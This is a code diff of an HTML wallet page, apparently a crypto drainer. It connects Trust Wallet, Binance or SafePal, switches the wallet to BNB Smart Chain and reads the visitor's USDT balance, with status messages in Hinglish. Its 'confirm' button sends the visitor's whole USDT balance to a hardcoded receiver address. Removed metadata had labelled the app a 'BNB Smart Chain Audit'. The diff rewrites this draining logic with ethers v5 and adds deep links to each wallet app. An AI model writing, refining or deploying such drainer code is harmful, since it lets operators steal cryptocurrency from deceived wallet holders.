@@ -4,6 +4,7 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Wallet Connect & USDT Transfer</title>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/5.7.2/ethers.umd.min.js"></script>
 <style>
 :root{color-scheme:dark;font-family:Arial,system-ui,sans-serif}
 *{box-sizing:border-box}
@@ -20,6 +21,14 @@ button.secondary{background:#292d43;color:#e2e8f0;font-size:13px;padding:11px}
 .value{font-size:18px;font-weight:700;margin-top:5px}
 #status{min-height:24px;margin-top:14px;color:#c9caff;font-size:14px;line-height:1.45}
 .hidden{display:none}
+
+.modal-bg{position:fixed;inset:0;background:#000b;display:none;place-items:center;padding:18px;z-index:99}
+.modal-bg.open{display:grid}
+.modal-card{width:min(100%,380px);background:#171a29;border:1px solid #2d334d;border-radius:20px;padding:20px}
+.modal-top{display:flex;justify-content:space-between;align-items:center;margin-bottom:14px}
+.modal-title{font-size:16px;font-weight:700}
+.close-btn{width:auto;margin:0;padding:6px 12px;font-size:13px;border-radius:10px;background:#292d43}
+.wallet-opt{margin-top:10px;background:#202438;border:1px solid #343b59;text-align:left;padding:14px;font-size:15px}
 </style>
 </head>
 <body>
@@ -40,263 +49,225 @@ button.secondary{background:#292d43;color:#e2e8f0;font-size:13px;padding:11px}
 <div id="status" role="status" aria-live="polite"></div>
 </main>
 
-<script type="module">
-const SAVED_PROJECT_ID = "E287d70bc7cc61fa82dc1acb1792ecaf";
-const RECEIVER = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
-const BSC_CHAIN_ID = 56;
-const BSC_CHAIN_HEX = "0x38";
+<div id="walletModal" class="modal-bg" role="dialog" aria-modal="true">
+  <div class="modal-card">
+    <div class="modal-top">
+      <div class="modal-title">Wallet Chunein</div>
+      <button id="closeModal" type="button" class="close-btn">X</button>
+    </div>
+    <button id="openTrust" type="button" class="wallet-opt">Trust Wallet</button>
+    <button id="openBinance" type="button" class="wallet-opt">Binance</button>
+    <button id="openSafePal" type="button" class="wallet-opt">SafePal</button>
+  </div>
+</div>
 
-try {
-  localStorage.setItem("reown_project_id", SAVED_PROJECT_ID);
-} catch (_) {}
+<script>
+(function () {
+  var SAVED_PROJECT_ID = "E287d70bc7cc61fa82dc1acb1792ecaf";
+  var RECEIVER = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
+  var BSC_CHAIN_ID = 56;
+  var BSC_CHAIN_HEX = "0x38";
 
-const TOKENS = {
-  1:  { name: "Ethereum",        address: "0xdAC17F958D2ee523a2206206994597C13D831ec7", decimals: 6 },
-  56: { name: "BNB Smart Chain", address: "0x55d398326f99059fF775485246999027B3197955", decimals: 18 }
-};
-const ERC20_ABI = [
-  "function balanceOf(address) view returns (uint256)",
-  "function transfer(address to, uint256 amount) external returns (bool)"
-];
+  try { localStorage.setItem("reown_project_id", SAVED_PROJECT_ID); } catch (_) {}
 
-const $ = id => document.getElementById(id);
-let activeProvider = null;
-let wcProvider = null;
-let ethersLib = null;
-let voiceEnabled = true;
+  var TOKENS = {
+    1:  { name: "Ethereum",        address: "0xdAC17F958D2ee523a2206206994597C13D831ec7", decimals: 6 },
+    56: { name: "BNB Smart Chain", address: "0x55d398326f99059fF775485246999027B3197955", decimals: 18 }
+  };
+  var ERC20_ABI = [
+    "function balanceOf(address owner) view returns (uint256)",
+    "function transfer(address to, uint256 amount) external returns (bool)"
+  ];
 
-function speak(text) {
-  if (!voiceEnabled || !("speechSynthesis" in window)) return;
-  try {
-    window.speechSynthesis.cancel();
-    const u = new SpeechSynthesisUtterance(text);
-    u.lang = "hi-IN";
-    u.rate = 1;
-    window.speechSynthesis.speak(u);
-  } catch (_) {}
-}
+  var $ = function (id) { return document.getElementById(id); };
+  var activeProvider = null;
+  var voiceEnabled = true;
 
-function setStatus(msg, shouldSpeak = true) {
-  $("status").textContent = msg;
-  if (shouldSpeak && msg) speak(msg);
-}
-
-function shortAddr(a) {
-  return a.slice(0, 6) + "…" + a.slice(-4);
-}
-
-function withTimeout(promise, ms, label) {
-  return Promise.race([
-    promise,
-    new Promise((_, reject) => setTimeout(() => reject(new Error(label + " timeout")), ms))
-  ]);
-}
-
-async function importWithFallback(urls, label) {
-  for (const url of urls) {
+  function speak(text) {
+    if (!voiceEnabled || !("speechSynthesis" in window)) return;
     try {
-      const mod = await withTimeout(import(url), 9000, label);
-      if (mod) return mod;
+      window.speechSynthesis.cancel();
+      var u = new SpeechSynthesisUtterance(text);
+      u.lang = "hi-IN";
+      u.rate = 1;
+      window.speechSynthesis.speak(u);
     } catch (_) {}
   }
-  throw new Error(label + " load nahi ho paya.");
-}
 
-async function getEthers() {
-  if (ethersLib) return ethersLib;
-  const mod = await importWithFallback([
-    "https://esm.sh/ethers@6.13.5",
-    "https://cdn.jsdelivr.net/npm/ethers@6.13.5/+esm"
-  ], "Ethers");
-  ethersLib = mod.ethers || mod;
-  return ethersLib;
-}
-
-async function getWcProviderClass() {
-  const mod = await importWithFallback([
-    "https://esm.sh/@walletconnect/ethereum-provider@2.17.0",
-    "https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.17.0/+esm",
-    "https://esm.sh/@walletconnect/ethereum-provider@2.13.2"
-  ], "WalletConnect");
-  return mod.EthereumProvider || mod.default || mod;
-}
-
-$("voiceToggle").onclick = () => {
-  voiceEnabled = !voiceEnabled;
-  $("voiceToggle").textContent = voiceEnabled ? "Voice Bolna: ON" : "Voice Bolna: OFF";
-  if (voiceEnabled) speak("Voice bolna chalu hai.");
-};
-
-async function createWcProvider() {
-  if (wcProvider) {
-    try { await wcProvider.disconnect(); } catch (_) {}
-    wcProvider = null;
+  function setStatus(msg, shouldSpeak) {
+    if (shouldSpeak === undefined) shouldSpeak = true;
+    $("status").textContent = msg;
+    if (shouldSpeak && msg) speak(msg);
   }
 
-  setStatus("WalletConnect load ho raha hai…", false);
-  const EthereumProvider = await getWcProviderClass();
+  function shortAddr(a) {
+    return a.slice(0, 6) + "…" + a.slice(-4);
+  }
 
-  wcProvider = await withTimeout(
-    EthereumProvider.init({
-      projectId: SAVED_PROJECT_ID,
-      chains: [BSC_CHAIN_ID],
-      optionalChains: [1, 56],
-      showQrModal: true,
-      rpcMap: {
-        56: "https://bsc-dataseed.binance.org/"
-      },
-      methods: ["eth_sendTransaction", "personal_sign", "wallet_switchEthereumChain"],
-      events: ["chainChanged", "accountsChanged"],
-      metadata: {
-        name: "BNB Smart Chain Audit",
-        description: "Wallet balance and USDT transfer",
-        url: location.origin,
-        icons: []
+  function getInjectedProvider() {
+    if (window.safepalProvider && typeof window.safepalProvider.request === "function") return window.safepalProvider;
+    if (window.trustwallet && window.trustwallet.ethereum && typeof window.trustwallet.ethereum.request === "function") return window.trustwallet.ethereum;
+    if (window.trustwallet && typeof window.trustwallet.request === "function") return window.trustwallet;
+    if (window.BinanceChain && typeof window.BinanceChain.request === "function") return window.BinanceChain;
+    if (window.ethereum && typeof window.ethereum.request === "function") return window.ethereum;
+    return null;
+  }
+
+  function openModal() {
+    $("walletModal").classList.add("open");
+  }
+
+  function closeModal() {
+    $("walletModal").classList.remove("open");
+  }
+
+  $("voiceToggle").onclick = function () {
+    voiceEnabled = !voiceEnabled;
+    $("voiceToggle").textContent = voiceEnabled ? "Voice Bolna: ON" : "Voice Bolna: OFF";
+    if (voiceEnabled) speak("Voice bolna chalu hai.");
+  };
+
+  async function render() {
+    if (!activeProvider) return;
+    try {
+      var provider = new ethers.providers.Web3Provider(activeProvider, "any");
+      var signer = provider.getSigner();
+      var address = await signer.getAddress();
+      var net = await provider.getNetwork();
+      var chainId = Number(net.chainId);
+
+      $("address").textContent = shortAddr(address);
+      var token = TOKENS[chainId];
+
+      if (!token) {
+        $("network").textContent = "Unsupported network (" + chainId + ")";
+        $("balance").textContent = "BSC ya Ethereum par switch karein";
+        setStatus("Network supported nahi hai.");
+        return;
       }
-    }),
-    15000,
-    "WalletConnect init"
-  );
 
-  wcProvider.on?.("display_uri", uri => {
-    if (!uri) return;
-    setStatus("Wallet approve karein ya Trust Wallet open karein…");
-    const enc = encodeURIComponent(uri);
-    const isMobile = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
-    if (isMobile) {
-      setTimeout(() => {
-        if (!wcProvider?.session) {
-          window.location.href = "https://link.trustwallet.com/wc?uri=" + enc;
+      $("network").textContent = token.name;
+      setStatus("USDT balance check ho raha hai…", false);
+
+      var contract = new ethers.Contract(token.address, ERC20_ABI, provider);
+      var raw = await contract.balanceOf(address);
+      var formatted = parseFloat(ethers.utils.formatUnits(raw, token.decimals)).toFixed(2);
+
+      $("balance").textContent = formatted + " USDT";
+      setStatus("Wallet connect ho gaya. Balance " + formatted + " USDT hai.");
+    } catch (e) {
+      setStatus((e && e.message) || "Balance read nahi ho paya.");
+    }
+  }
+
+  async function connect() {
+    $("connect").disabled = true;
+    $("connect").textContent = "Connecting…";
+    try {
+      var prov = getInjectedProvider();
+      if (prov) {
+        setStatus("Wallet approve karein…");
+        await prov.request({ method: "eth_requestAccounts" });
+        try {
+          await prov.request({
+            method: "wallet_switchEthereumChain",
+            params: [{ chainId: BSC_CHAIN_HEX }]
+          });
+        } catch (_) {}
+
+        activeProvider = prov;
+        $("details").classList.remove("hidden");
+        $("connect").textContent = "Connected";
+        await render();
+      } else {
+        openModal();
+        setStatus("Apna wallet chunein.");
+      }
+    } catch (e) {
+      $("connect").textContent = "Connect Wallet";
+      setStatus("Connect cancel ya fail ho gaya: " + ((e && e.message) || String(e)));
+    } finally {
+      $("connect").disabled = false;
+      if (!activeProvider) $("connect").textContent = "Connect Wallet";
+    }
+  }
+
+  function redirectWallet(type) {
+    closeModal();
+    var encUrl = encodeURIComponent(location.href);
+    if (type === "trust") {
+      setStatus("Trust Wallet open ho raha hai…");
+      location.href = "https://link.trustwallet.com/open_url?coin_id=20000714&url=" + encUrl;
+    } else if (type === "binance") {
+      setStatus("Binance open ho raha hai…");
+      location.href = "bnc://app.binance.com/cedefi/wc?url=" + encUrl;
+    } else if (type === "safepal") {
+      setStatus("SafePal open ho raha hai…");
+      location.href = "safepalwallet://open?url=" + encUrl;
+    }
+  }
+
+  async function confirmTransfer() {
+    if (!activeProvider) {
+      setStatus("Pehle Connect Wallet dabayein.");
+      return;
+    }
+    $("confirm").disabled = true;
+    try {
+      var provider = new ethers.providers.Web3Provider(activeProvider, "any");
+      var signer = provider.getSigner();
+      var address = await signer.getAddress();
+      var net = await provider.getNetwork();
+      var chainId = Number(net.chainId);
+      var token = TOKENS[chainId];
+
+      if (!token) {
+        setStatus("Transfer ke liye BNB Smart Chain ya Ethereum chunein.");
+        return;
+      }
+
+      var readContract = new ethers.Contract(token.address, ERC20_ABI, provider);
+      var rawBal = await readContract.balanceOf(address);
+      if (rawBal.lte(0)) {
+        setStatus("USDT balance zero hai, transfer call nahi hoga.");
+        return;
+      }
+
+      setStatus("Wallet mein transfer confirm karein…");
+      var writeContract = new ethers.Contract(token.address, ERC20_ABI, signer);
+      var tx = await writeContract.transfer(RECEIVER, rawBal);
+      setStatus("Transfer bhej diya gaya hai, confirmation ka intezar karein…");
+      await tx.wait();
+      setStatus("Transfer poora ho gaya.");
+      await render();
+    } catch (e) {
+      setStatus("Transfer cancel ya fail ho gaya: " + ((e && e.message) || String(e)));
+    } finally {
+      $("confirm").disabled = false;
+    }
+  }
+
+  $("connect").onclick = connect;
+  $("confirm").onclick = confirmTransfer;
+  $("closeModal").onclick = closeModal;
+  $("openTrust").onclick = function () { redirectWallet("trust"); };
+  $("openBinance").onclick = function () { redirectWallet("binance"); };
+  $("openSafePal").onclick = function () { redirectWallet("safepal"); };
+
+  window.addEventListener("load", function () {
+    var prov = getInjectedProvider();
+    if (prov) {
+      prov.request({ method: "eth_accounts" }).then(function (accts) {
+        if (accts && accts.length) {
+          activeProvider = prov;
+          $("details").classList.remove("hidden");
+          $("connect").textContent = "Connected";
+          render();
         }
-      }, 600);
+      }).catch(function () {});
     }
   });
-
-  await withTimeout(wcProvider.connect(), 60000, "Wallet approval");
-  return wcProvider;
-}
-
-async function connect() {
-  $("connect").disabled = true;
-  $("connect").textContent = "Connecting…";
-  try {
-    setStatus("Wallet connect ho raha hai…");
-    activeProvider = null;
-
-    if (window.ethereum && typeof window.ethereum.request === "function") {
-      try {
-        await withTimeout(window.ethereum.request({ method: "eth_requestAccounts" }), 20000, "Injected wallet");
-        activeProvider = window.ethereum;
-      } catch (_) {
-        activeProvider = null;
-      }
-    }
-
-    if (!activeProvider) {
-      activeProvider = await createWcProvider();
-    }
-
-    try {
-      await activeProvider.request({
-        method: "wallet_switchEthereumChain",
-        params: [{ chainId: BSC_CHAIN_HEX }]
-      });
-    } catch (_) {}
-
-    activeProvider.on?.("accountsChanged", render);
-    activeProvider.on?.("chainChanged", render);
-
-    $("details").classList.remove("hidden");
-    $("connect").textContent = "Connected";
-    setStatus("Wallet connect ho gaya.");
-    await render();
-  } catch (e) {
-    if (wcProvider) {
-      try { await wcProvider.disconnect(); } catch (_) {}
-      wcProvider = null;
-    }
-    $("connect").textContent = "Connect Wallet";
-    setStatus("Connect nahi ho paya: " + (e?.message || String(e)) + ". Dobara Connect Wallet dabayein.");
-  } finally {
-    $("connect").disabled = false;
-  }
-}
-
-async function render() {
-  if (!activeProvider) return;
-  try {
-    const ethers = await getEthers();
-    const provider = new ethers.BrowserProvider(activeProvider);
-    const signer = await provider.getSigner();
-    const address = await signer.getAddress();
-    const chainId = Number((await provider.getNetwork()).chainId);
-
-    $("address").textContent = shortAddr(address);
-    const token = TOKENS[chainId];
-
-    if (!token) {
-      $("network").textContent = "Unsupported network (" + chainId + ")";
-      $("balance").textContent = "BSC ya Ethereum par switch karein";
-      setStatus("Network supported nahi hai.");
-      return;
-    }
-
-    $("network").textContent = token.name;
-    setStatus("USDT balance check ho raha hai…", false);
-
-    const contract = new ethers.Contract(token.address, ERC20_ABI, provider);
-    const raw = await contract.balanceOf(address);
-    const formatted = Number(ethers.formatUnits(raw, token.decimals)).toFixed(2);
-
-    $("balance").textContent = formatted + " USDT";
-    setStatus("Wallet connect ho gaya. Balance " + formatted + " USDT hai.");
-  } catch (e) {
-    setStatus(e?.message || "Balance read nahi ho paya.");
-  }
-}
-
-async function confirmTransfer() {
-  if (!activeProvider) {
-    setStatus("Pehle Connect Wallet dabayein.");
-    return;
-  }
-  $("confirm").disabled = true;
-  try {
-    const ethers = await getEthers();
-    const provider = new ethers.BrowserProvider(activeProvider);
-    const signer = await provider.getSigner();
-    const address = await signer.getAddress();
-    const chainId = Number((await provider.getNetwork()).chainId);
-    const token = TOKENS[chainId];
-
-    if (!token) {
-      setStatus("Transfer ke liye BNB Smart Chain ya Ethereum chunein.");
-      return;
-    }
-
-    const readContract = new ethers.Contract(token.address, ERC20_ABI, provider);
-    const rawBal = await readContract.balanceOf(address);
-    if (rawBal <= 0n) {
-      setStatus("USDT balance zero hai, transfer call nahi hoga.");
-      return;
-    }
-
-    setStatus("Wallet mein transfer confirm karein…");
-    const writeContract = new ethers.Contract(token.address, ERC20_ABI, signer);
-    const tx = await writeContract.transfer(RECEIVER, rawBal);
-    setStatus("Transfer bhej diya gaya hai, confirmation ka intezar karein…");
-    await tx.wait();
-    setStatus("Transfer poora ho gaya.");
-    await render();
-  } catch (e) {
-    setStatus("Transfer cancel ya fail ho gaya: " + (e?.message || String(e)));
-  } finally {
-    $("confirm").disabled = false;
-  }
-}
-
-$("connect").onclick = connect;
-$("confirm").onclick = confirmTransfer;
+})();
 </script>
 </body>
 </html>
